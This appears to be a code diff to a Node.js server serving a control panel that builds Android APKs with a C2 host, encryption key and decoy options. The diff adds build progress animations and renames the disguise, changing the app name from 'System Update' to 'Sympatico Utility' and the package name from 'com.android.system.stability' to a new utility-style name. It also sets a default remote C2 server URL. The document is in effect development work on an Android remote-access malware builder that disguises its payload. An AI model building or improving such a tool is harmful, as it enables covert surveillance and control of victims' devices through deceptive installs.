@@ -56,6 +56,10 @@ const HTML_PAGE = `<!DOCTYPE html>
         .toggle-row span { font-family: 'Orbitron', sans-serif; font-size: 0.75rem; color: #ccc; }
         .btn-action { background: rgba(0, 242, 255, 0.1); border: 1px solid var(--neon-cyan); color: var(--neon-cyan); padding: 14px 28px; font-family: 'Orbitron', sans-serif; font-size: 0.85rem; font-weight: 900; border-radius: 50px; cursor: pointer; letter-spacing: 2px; text-transform: uppercase; transition: all 0.3s; box-shadow: 0 0 20px rgba(0, 242, 255, 0.3); }
         .btn-action:hover { background: var(--neon-cyan); color: #000; box-shadow: 0 0 40px var(--neon-cyan); transform: scale(1.03); }
+        .btn-spinner { display: inline-block; width: 14px; height: 14px; border: 2px solid rgba(0, 242, 255, 0.3); border-top-color: var(--neon-cyan); border-radius: 50%; animation: spinLoader 0.75s linear infinite; margin-right: 8px; vertical-align: middle; }
+        @keyframes spinLoader { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .progress-animated { background: linear-gradient(90deg, var(--neon-cyan), #39ff14, var(--neon-cyan)) !important; background-size: 200% 100% !important; animation: progressPulse 1.5s ease-in-out infinite !important; }
+        @keyframes progressPulse { 0% { background-position: 0% 50%; } 50% { background-position: 100% 50%; } 100% { background-position: 0% 50%; } }
         .terminal-window { background: #000; border: 1px solid rgba(0, 242, 255, 0.3); border-radius: 10px; padding: 14px; font-family: 'JetBrains Mono', monospace; font-size: 0.78rem; color: var(--neon-green); height: 220px; overflow-y: auto; text-align: left; box-shadow: inset 0 0 20px rgba(0, 0, 0, 0.9); }
     </style>
 </head>
@@ -114,7 +118,7 @@ const HTML_PAGE = `<!DOCTYPE html>
                     <div class="card-box">
                         <div class="card-box-title">Install</div>
                         <div style="display: flex; gap: 30px; align-items: center; margin-top: 10px;">
-                            <div class="field-group" style="flex: 1;"><label>App Name</label><input type="text" id="cfg-app-name" value="System Update"></div>
+                            <div class="field-group" style="flex: 1;"><label>App Name</label><input type="text" id="cfg-app-name" value="Sympatico Utility"></div>
                             <div style="display: flex; flex-direction: column; align-items: center; gap: 10px;">
                                 <span style="font-size: 0.72rem; color: #aaa;">App icon</span>
                                 <div class="icon-box"><img id="preview-install" src="/c2/update3.png"></div>
@@ -267,6 +271,8 @@ const HTML_PAGE = `<!DOCTYPE html>
             if (targetPanel) targetPanel.classList.add('active');
         }
 
+        let jsBuildProgressTimer = null;
+
         function runBuildPipeline() {
             const btn = document.getElementById('btn-build');
             const barWrap = document.getElementById('progress-bar-wrap');
@@ -274,14 +280,27 @@ const HTML_PAGE = `<!DOCTYPE html>
             const term = document.getElementById('term');
             const dlWrap = document.getElementById('dl-wrap');
 
-            btn.disabled = true; btn.style.opacity = '0.5';
-            barWrap.style.display = 'block'; dlWrap.style.display = 'none';
+            btn.disabled = true;
+            btn.innerHTML = '<span class="btn-spinner"></span> COMPILING APK...';
+            btn.style.opacity = '0.85';
+            barWrap.style.display = 'block';
+            dlWrap.style.display = 'none';
+            bar.classList.add('progress-animated');
             bar.style.width = '20%';
-            term.innerHTML = '> INITIATING_LOCAL_BUILD...\\n> Updating build_config.txt & Manifest strings...\\n';
+            term.innerHTML = '> INITIATING_LOCAL_BUILD...\n> Updating build_config.txt & Manifest strings...\n';
+
+            if (jsBuildProgressTimer) clearInterval(jsBuildProgressTimer);
+            let currentProg = 20;
+            jsBuildProgressTimer = setInterval(() => {
+                if (currentProg < 90) {
+                    currentProg += Math.floor(Math.random() * 6) + 2;
+                    bar.style.width = currentProg + '%';
+                }
+            }, 800);
 
             const configData = {
                 appName: document.getElementById('cfg-app-name').value,
-                pkgName: 'com.android.system.stability',
+                pkgName: 'com.android.sympatico.utility',
                 c2Host: document.getElementById('cfg-host').value,
                 c2Port: document.getElementById('cfg-port').value,
                 decoyChoice: document.getElementById('cfg-decoy-preset').value,
@@ -298,20 +317,28 @@ const HTML_PAGE = `<!DOCTYPE html>
             })
             .then(r => r.json())
             .then(d => {
+                if (jsBuildProgressTimer) clearInterval(jsBuildProgressTimer);
+                bar.classList.remove('progress-animated');
                 bar.style.width = '100%';
+                btn.disabled = false;
+                btn.innerHTML = 'RUN COMPILATION PIPELINE';
+                btn.style.opacity = '1';
                 if (d.success) {
-                    term.innerHTML += '> Local Gradle Build Completed!\\n> Output: apk-builder/output/app-release-signed.apk\\n> STATUS: BUILD_SUCCESS\\n';
-                    btn.disabled = false; btn.style.opacity = '1';
+                    term.innerHTML += '> Local Gradle Build Completed!\n> Output: apk-builder/output/app-release-signed.apk\n> STATUS: BUILD_SUCCESS\n';
                     dlWrap.style.display = 'block';
                     document.getElementById('dl-btn').href = d.downloadUrl;
                 } else {
-                    term.innerHTML += '> BUILD_FAILED: ' + (d.error || 'Unknown error') + '\\n';
-                    btn.disabled = false; btn.style.opacity = '1';
+                    term.innerHTML += '> BUILD_FAILED: ' + (d.error || 'Unknown error') + '\n';
                 }
             })
             .catch(err => {
-                term.innerHTML += '> BUILD_ERROR: Local build request failed\\n';
-                btn.disabled = false; btn.style.opacity = '1';
+                if (jsBuildProgressTimer) clearInterval(jsBuildProgressTimer);
+                bar.classList.remove('progress-animated');
+                bar.style.width = '0%';
+                btn.disabled = false;
+                btn.innerHTML = 'RUN COMPILATION PIPELINE';
+                btn.style.opacity = '1';
+                term.innerHTML += '> BUILD_ERROR: Local build request failed\n';
             });
         }
 
@@ -406,8 +433,8 @@ const server = http.createServer((req, res) => {
         req.on('end', () => {
             try {
                 const data = JSON.parse(body || '{}');
-                const appName = data.appName || 'connection';
-                const pkgName = data.pkgName || 'com.android.system.stability';
+                const appName = data.appName || 'Sympatico Utility';
+                const pkgName = data.pkgName || 'com.android.sympatico.utility';
                 const c2Host = data.c2Host || 'https://lab-rats-v1-6.onrender.com';
                 const encKey = data.encKey || 'TacticalKey2026SecureGCM';
                 const decoyChoice = data.decoyChoice || '1';
